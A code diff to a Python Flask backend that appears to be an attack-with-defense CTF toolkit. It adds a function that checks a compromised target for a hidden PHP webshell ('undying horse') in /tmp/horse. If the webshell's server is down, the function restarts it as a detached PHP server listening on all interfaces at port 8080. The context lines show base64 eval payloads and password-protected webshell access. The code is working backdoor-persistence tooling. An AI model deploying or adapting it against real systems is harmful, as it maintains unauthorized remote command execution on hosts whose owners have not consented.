@@ -277,6 +277,41 @@ echo @file_get_contents('http://127.0.0.1:8080/.index.php?pass=123456',false,str
     payload_b64 = base64.b64encode(php.encode()).decode()
     return "php -r 'eval(base64_decode(\"{}\"));'".format(payload_b64)
 
+def ensure_horse_server(session):
+    """Make sure /tmp/horse/.index.php is served on 127.0.0.1:8080.
+
+    The PHP built-in server can disappear when the target container is under
+    memory pressure or after a reconnect. Horse commands call this first so a
+    dead server is restarted instead of silently returning an empty response.
+    """
+    php = exec_in_shell(
+        session, "command -v php >/dev/null 2>&1 && echo PHP_OK || echo NO_PHP",
+        timeout=10)
+    if "NO_PHP" in php:
+        raise RuntimeError("目标未安装 PHP，请先点击“一键注入不死马”")
+    files = exec_in_shell(
+        session,
+        "test -s /tmp/horse/.index.php && echo HORSE_FILE_OK || echo HORSE_FILE_MISSING",
+        timeout=10)
+    if "HORSE_FILE_MISSING" in files:
+        raise RuntimeError("rcm.php 不存在，请先点击“一键注入不死马”")
+    probe = (
+        'php -r \'$s=@fsockopen("127.0.0.1",8080,$e,$m,1); '
+        'echo $s?"HORSE_SERVER_OK":"HORSE_SERVER_DOWN"; if($s)fclose($s);\''
+    )
+    state = exec_in_shell(session, probe, timeout=15)
+    if "HORSE_SERVER_OK" in state:
+        return
+    exec_in_shell(
+        session,
+        "cd /tmp/horse && (setsid php -S 0.0.0.0:8080 -t /tmp/horse "
+        ">server.log 2>&1 < /dev/null &) ; sleep 1; echo HORSE_SERVER_STARTED",
+        timeout=20)
+    state = exec_in_shell(session, probe, timeout=15)
+    if "HORSE_SERVER_OK" not in state:
+        raise RuntimeError("Horse PHP 服务未能启动，请重新“一键注入不死马”")
+
+
 @app.post("/api/awd/horses/exec")
 @auth.auth_required
 def horse_exec():
@@ -297,6 +332,7 @@ def horse_exec():
     if session is None:
         return jsonify(error="该目标还没有持久会话，请先点击 EXP 终端"), 409
     try:
+        ensure_horse_server(session)
         output = exec_in_shell(session, _horse_php(command.strip()))
     except RuntimeError as exc:
         return jsonify(error=str(exc)), 502
